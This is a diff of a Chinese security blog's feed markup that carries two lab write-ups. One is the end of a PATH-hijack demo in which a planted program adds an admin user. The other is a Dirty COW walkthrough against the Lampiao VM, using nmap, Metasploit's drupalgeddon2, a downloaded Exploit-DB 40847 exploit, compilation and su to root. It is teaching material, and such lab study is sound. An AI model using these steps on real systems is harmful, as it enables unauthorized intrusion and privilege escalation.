-<h4 id="8-登录拓扑图右侧上方的目标主机1用户名密码administratorcom1234单击桌面左下角的开始菜单在搜索框内输入cmd单击cmdexe程序打开命令窗口如图所示执行命令ipconfig结果并没有出现ip地址等信息而是出现了一个一闪而过的命令终端如图所示再执行命令net-user发现新增一个名为as的用户说明恶意程序执行成功此后攻击者可利用此管理员账户进行更深入渗透操作如图所示">（8） 登录拓扑图右侧上方的目标主机1，用户名/密码：administrator/com.1234。单击桌面左下角的【开始】菜单，在搜索框内输入cmd，单击cmd.exe程序，打开命令窗口，如图所示。执行命令ipconfig，结果并没有出现IP地址等信息，而是出现了一个一闪而过的命令终端，如图所示。再执行命令net user，发现新增一个名为as的用户，说明恶意程序执行成功，此后攻击者可利用此管理员账户进行更深入渗透操作。如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-e03d0e6ac3cf.webp">
-        <img src="/images/security/sec-e03d0e6ac3cf.webp"
-             alt="PATH 环境变量配置错误：（8） 登录拓扑图右侧上方的目标主机1，用户名/密码：administrator/com.…"
-             
-             loading="lazy" decoding="async" width="609" height="724"/>
-    </a>
-</div>
+<h4 id="8-登录拓扑图右侧上方的目标主机1用户名密码administratorcom1234单击桌面左下角的开始菜单在搜索框内输入cmd单击cmdexe程序打开命令窗口如图所示执行命令ipconfig结果并没有出现ip地址等信息而是出现了一个一闪而过的命令终端如图所示再执行命令net-user发现新增一个名为as的用户说明恶意程序执行成功此后攻击者可利用此管理员账户进行更深入渗透操作如图所示">（8） 登录拓扑图右侧上方的目标主机1，用户名/密码：administrator/com.1234。单击桌面左下角的【开始】菜单，在搜索框内输入cmd，单击cmd.exe程序，打开命令窗口，如图所示。执行命令ipconfig，结果并没有出现IP地址等信息，而是出现了一个一闪而过的命令终端，如图所示。再执行命令net user，发现新增一个名为as的用户，说明恶意程序执行成功，此后攻击者可利用此管理员账户进行更深入渗透操作。如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-e03d0e6ac3cf.webp">
+    <img src="/images/security/sec-e03d0e6ac3cf.webp"
+         alt="PATH 环境变量配置错误：（8） 登录拓扑图右侧上方的目标主机1，用户名/密码：administrator/com.…"
+         
+         loading="lazy" decoding="async" width="609" height="724"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-fdd3a1b652d2.webp">
-        <img src="/images/security/sec-fdd3a1b652d2.webp"
-             alt="PATH 环境变量配置错误：（8） 登录拓扑图右侧上方的目标主机1，用户名/密码：administrator/com.…"
-             
-             loading="lazy" decoding="async" width="409" height="103"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-fdd3a1b652d2.webp">
+    <img src="/images/security/sec-fdd3a1b652d2.webp"
+         alt="PATH 环境变量配置错误：（8） 登录拓扑图右侧上方的目标主机1，用户名/密码：administrator/com.…"
+         
+         loading="lazy" decoding="async" width="409" height="103"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-a1f4ac5b0549.webp">
-        <img src="/images/security/sec-a1f4ac5b0549.webp"
-             alt="PATH 环境变量配置错误：（8） 登录拓扑图右侧上方的目标主机1，用户名/密码：administrator/com.…"
-             
-             loading="lazy" decoding="async" width="801" height="268"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a1f4ac5b0549.webp">
+    <img src="/images/security/sec-a1f4ac5b0549.webp"
+         alt="PATH 环境变量配置错误：（8） 登录拓扑图右侧上方的目标主机1，用户名/密码：administrator/com.…"
+         
+         loading="lazy" decoding="async" width="801" height="268"/>
+</a>
 </p>
 ]]></content:encoded>
     </item>
@@ -1146,14 +984,12 @@ SUID 权限的文件所属者 X 变为 S。</p>
       <description>本次实验使用vulnhub平台的Lampiao靶场复现脏牛漏洞。</description>
       <content:encoded><![CDATA[<p>本次实验使用vulnhub平台的Lampiao靶场复现脏牛漏洞</p>
 <h2 id="实验步骤">实验步骤</h2><h3 id="1配置环境">1、配置环境</h3><p>配置为同一网络环境，攻击机Kali和靶机选择NAT模式</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-83fa50bc2fa9.webp">
-        <img src="/images/security/sec-83fa50bc2fa9.webp"
-             alt="Linux 脏牛漏洞提权实验报告：1、配置环境 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1033" height="607"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-83fa50bc2fa9.webp">
+    <img src="/images/security/sec-83fa50bc2fa9.webp"
+         alt="Linux 脏牛漏洞提权实验报告：1、配置环境 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1033" height="607"/>
+</a>
 </p>
 <h3 id="2ip探测">2、IP探测</h3><p>在Kali上，使用<code>ifconfig</code>查看本机IP为192.168.207.129</p>
 <div class="highlight"><div class="chroma">
@@ -1164,14 +1000,12 @@ SUID 权限的文件所属者 X 变为 S。</p>
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ifconfig
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-429c5d2deda7.webp">
-        <img src="/images/security/sec-429c5d2deda7.webp"
-             alt="Linux 脏牛漏洞提权实验报告：2、IP探测 配图 2"
-             
-             loading="lazy" decoding="async" width="1416" height="703"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-429c5d2deda7.webp">
+    <img src="/images/security/sec-429c5d2deda7.webp"
+         alt="Linux 脏牛漏洞提权实验报告：2、IP探测 配图 2"
+         
+         loading="lazy" decoding="async" width="1416" height="703"/>
+</a>
 </p>
 <p>使用<code>nmap</code>工具扫描整个网段，探测靶机的IP地址为192.168.207.130</p>
 <div class="highlight"><div class="chroma">
@@ -1182,14 +1016,12 @@ SUID 权限的文件所属者 X 变为 S。</p>
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">nmap 192.168.207.0/24
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-76389f229f6e.webp">
-        <img src="/images/security/sec-76389f229f6e.webp"
-             alt="Linux 脏牛漏洞提权实验报告：2、IP探测 配图 3"
-             
-             loading="lazy" decoding="async" width="1174" height="1153"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-76389f229f6e.webp">
+    <img src="/images/security/sec-76389f229f6e.webp"
+         alt="Linux 脏牛漏洞提权实验报告：2、IP探测 配图 3"
+         
+         loading="lazy" decoding="async" width="1174" height="1153"/>
+</a>
 </p>
 <p>继续探测靶机端口开放的服务，发现22、80、1898端口开放服务</p>
 <div class="highlight"><div class="chroma">
@@ -1200,34 +1032,28 @@ SUID 权限的文件所属者 X 变为 S。</p>
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">nmap -p 1-65535 192.168.207.130
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-c30200f7dd88.webp">
-        <img src="/images/security/sec-c30200f7dd88.webp"
-             alt="Linux 脏牛漏洞提权实验报告：2、IP探测 配图 4"
-             
-             loading="lazy" decoding="async" width="1138" height="477"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-c30200f7dd88.webp">
+    <img src="/images/security/sec-c30200f7dd88.webp"
+         alt="Linux 脏牛漏洞提权实验报告：2、IP探测 配图 4"
+         
+         loading="lazy" decoding="async" width="1138" height="477"/>
+</a>
 </p>
 <p><strong>192.168.207.130:80</strong></p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-bf198963fdc7.webp">
-        <img src="/images/security/sec-bf198963fdc7.webp"
-             alt="Linux 脏牛漏洞提权实验报告：2、IP探测 配图 5"
-             
-             loading="lazy" decoding="async" width="804" height="1137"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-bf198963fdc7.webp">
+    <img src="/images/security/sec-bf198963fdc7.webp"
+         alt="Linux 脏牛漏洞提权实验报告：2、IP探测 配图 5"
+         
+         loading="lazy" decoding="async" width="804" height="1137"/>
+</a>
 </p>
 <p><strong>192.168.207.130:1898</strong></p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-c290268627fa.webp">
-        <img src="/images/security/sec-c290268627fa.webp"
-             alt="Linux 脏牛漏洞提权实验报告：2、IP探测 配图 6"
-             
-             loading="lazy" decoding="async" width="1440" height="1058"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-c290268627fa.webp">
+    <img src="/images/security/sec-c290268627fa.webp"
+         alt="Linux 脏牛漏洞提权实验报告：2、IP探测 配图 6"
+         
+         loading="lazy" decoding="async" width="1440" height="1058"/>
+</a>
 </p>
 <p>发现1898端口的网页底部存在“Powered by Drupal”字样，得知该网站通过Drupal CMS搭建，可能存在历史漏洞</p>
 <h3 id="3漏洞利用">3、漏洞利用</h3><p>通过<code>msfconsole</code>打开msf控制台，搜索Drupal相关模块</p>
@@ -1241,14 +1067,12 @@ SUID 权限的文件所属者 X 变为 S。</p>
 </span></span><span class="line"><span class="cl">search Drupal
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-e29b9492d746.webp">
-        <img src="/images/security/sec-e29b9492d746.webp"
-             alt="Linux 脏牛漏洞提权实验报告：3、漏洞利用 配图 7"
-             
-             loading="lazy" decoding="async" width="1440" height="391"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-e29b9492d746.webp">
+    <img src="/images/security/sec-e29b9492d746.webp"
+         alt="Linux 脏牛漏洞提权实验报告：3、漏洞利用 配图 7"
+         
+         loading="lazy" decoding="async" width="1440" height="391"/>
+</a>
 </p>
 <p>使用<code>exploit/unix/webapp/drupal_drupalgeddon2</code>模块，<code>options</code>查看具体参数，需要配置靶机IP和PORT，命令如下</p>
 <div class="highlight"><div class="chroma">
@@ -1265,23 +1089,19 @@ SUID 权限的文件所属者 X 变为 S。</p>
 </span></span><span class="line"><span class="cl">set RPORT 1898
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b6b477024f1e.webp">
-        <img src="/images/security/sec-b6b477024f1e.webp"
-             alt="Linux 脏牛漏洞提权实验报告：3、漏洞利用 配图 8"
-             
-             loading="lazy" decoding="async" width="1440" height="625"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b6b477024f1e.webp">
+    <img src="/images/security/sec-b6b477024f1e.webp"
+         alt="Linux 脏牛漏洞提权实验报告：3、漏洞利用 配图 8"
+         
+         loading="lazy" decoding="async" width="1440" height="625"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-d590abbc3302.webp">
-        <img src="/images/security/sec-d590abbc3302.webp"
-             alt="Linux 脏牛漏洞提权实验报告：3、漏洞利用 配图 9"
-             
-             loading="lazy" decoding="async" width="1306" height="139"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-d590abbc3302.webp">
+    <img src="/images/security/sec-d590abbc3302.webp"
+         alt="Linux 脏牛漏洞提权实验报告：3、漏洞利用 配图 9"
+         
+         loading="lazy" decoding="async" width="1306" height="139"/>
+</a>
 </p>
 <p>使用<code>exploit</code>或<code>run</code>命令运行，运行成功，使用<code>getuid</code>命令查看当前用户权限，当前权限不是root权限，需提权</p>
 <div class="highlight"><div class="chroma">
@@ -1294,53 +1114,43 @@ SUID 权限的文件所属者 X 变为 S。</p>
 </span></span><span class="line"><span class="cl">getuid
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-d10ab53722fb.webp">
-        <img src="/images/security/sec-d10ab53722fb.webp"
-             alt="Linux 脏牛漏洞提权实验报告：3、漏洞利用 配图 10"
-             
-             loading="lazy" decoding="async" width="1440" height="252"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-d10ab53722fb.webp">
+    <img src="/images/security/sec-d10ab53722fb.webp"
+         alt="Linux 脏牛漏洞提权实验报告：3、漏洞利用 配图 10"
+         
+         loading="lazy" decoding="async" width="1440" height="252"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-82df9e68e8af.webp">
-        <img src="/images/security/sec-82df9e68e8af.webp"
-             alt="Linux 脏牛漏洞提权实验报告：3、漏洞利用 配图 11"
-             
-             loading="lazy" decoding="async" width="657" height="148"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-82df9e68e8af.webp">
+    <img src="/images/security/sec-82df9e68e8af.webp"
+         alt="Linux 脏牛漏洞提权实验报告：3、漏洞利用 配图 11"
+         
+         loading="lazy" decoding="async" width="657" height="148"/>
+</a>
 </p>
 <h3 id="4脏牛提权">4、脏牛提权</h3><p>上传<code>linux-exploit-suggester.sh</code>脚本，下载地址：https://github.com/The-Z-Labs/linux-exploit-suggester</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-db7410f4802a.webp">
-        <img src="/images/security/sec-db7410f4802a.webp"
-             alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 12"
-             
-             loading="lazy" decoding="async" width="1440" height="90"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-db7410f4802a.webp">
+    <img src="/images/security/sec-db7410f4802a.webp"
+         alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 12"
+         
+         loading="lazy" decoding="async" width="1440" height="90"/>
+</a>
 </p>
 <p>进入shell模式，运行脚本失败，没有权限(Permission denied)，更改文件的执行权限后，可以运行</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-ee53d70ca24c.webp">
-        <img src="/images/security/sec-ee53d70ca24c.webp"
-             alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 13"
-             
-             loading="lazy" decoding="async" width="777" height="306"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-ee53d70ca24c.webp">
+    <img src="/images/security/sec-ee53d70ca24c.webp"
+         alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 13"
+         
+         loading="lazy" decoding="async" width="777" height="306"/>
+</a>
 </p>
 <p>执行成功后，显示相应的提权漏洞，其中就有脏牛漏洞（CVE-2016-5195）</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-0e1285dbac26.webp">
-        <img src="/images/security/sec-0e1285dbac26.webp"
-             alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 14"
-             
-             loading="lazy" decoding="async" width="1440" height="364"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-0e1285dbac26.webp">
+    <img src="/images/security/sec-0e1285dbac26.webp"
+         alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 14"
+         
+         loading="lazy" decoding="async" width="1440" height="364"/>
+</a>
 </p>
 <p>根据给出的EXP地址，在Kali下载对应EXP，也可以下载官方EXP：https://github.com/gbonacini/CVE-2016-5195</p>
 <div class="highlight"><div class="chroma">
@@ -1351,14 +1161,12 @@ SUID 权限的文件所属者 X 变为 S。</p>
 <pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">wget</span> <span class="n">https</span><span class="p">:</span><span class="o">//</span><span class="n">www</span><span class="o">.</span><span class="n">exploit</span><span class="o">-</span><span class="n">db</span><span class="o">.</span><span class="n">com</span><span class="o">/</span><span class="n">download</span><span class="o">/</span><span class="mi">40847</span>  <span class="o">//</span><span class="err">这里使用这个</span><span class="n">EXP</span><span class="err">！！！</span>
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-225ca5d6dc87.webp">
-        <img src="/images/security/sec-225ca5d6dc87.webp"
-             alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 15"
-             
-             loading="lazy" decoding="async" width="1440" height="283"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-225ca5d6dc87.webp">
+    <img src="/images/security/sec-225ca5d6dc87.webp"
+         alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 15"
+         
+         loading="lazy" decoding="async" width="1440" height="283"/>
+</a>
 </p>
 <p>下载成功后，将EXP上传到靶机，命名为yunxuan.cpp</p>
 <div class="highlight"><div class="chroma">
@@ -1369,14 +1177,12 @@ SUID 权限的文件所属者 X 变为 S。</p>
 <pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">upload</span> <span class="o">/</span><span class="n">root</span><span class="o">/</span><span class="mi">40847</span> <span class="o">/</span><span class="n">tmp</span><span class="o">/</span><span class="n">yunxuan</span><span class="o">.</span><span class="n">cpp</span>
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-994351206c54.webp">
-        <img src="/images/security/sec-994351206c54.webp"
-             alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 16"
-             
-             loading="lazy" decoding="async" width="1318" height="175"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-994351206c54.webp">
+    <img src="/images/security/sec-994351206c54.webp"
+         alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 16"
+         
+         loading="lazy" decoding="async" width="1318" height="175"/>
+</a>
 </p>
 <p>进入shell模式，对.cpp文件进行编译，编译后得到dcow文件。运行dcow文件，得到root账户密码为dirtyCowFun</p>
 <div class="highlight"><div class="chroma">
@@ -1391,14 +1197,12 @@ SUID 权限的文件所属者 X 变为 S。</p>
 </span></span><span class="line"><span class="cl">./dcow   //执行dcow文件
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-0a5706d4067d.webp">
-        <img src="/images/security/sec-0a5706d4067d.webp"
-             alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 17"
-             
-             loading="lazy" decoding="async" width="1294" height="479"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-0a5706d4067d.webp">
+    <img src="/images/security/sec-0a5706d4067d.webp"
+         alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 17"
+         
+         loading="lazy" decoding="async" width="1294" height="479"/>
+</a>
 </p>
 <p>使用<code>su root</code>命令切换为root用户，输入得到的root密码，提权成功</p>
 <div class="highlight"><div class="chroma">
@@ -1411,14 +1215,12 @@ SUID 权限的文件所属者 X 变为 S。</p>
 </span></span><span class="line"><span class="cl">whoami
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-a237e34f89c8.webp">
-        <img src="/images/security/sec-a237e34f89c8.webp"
-             alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 18"
-             
-             loading="lazy" decoding="async" width="553" height="255"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a237e34f89c8.webp">
+    <img src="/images/security/sec-a237e34f89c8.webp"
+         alt="Linux 脏牛漏洞提权实验报告：4、脏牛提权 配图 18"
+         
+         loading="lazy" decoding="async" width="553" height="255"/>
+</a>
 </p>
 ]]></content:encoded>
     </item>
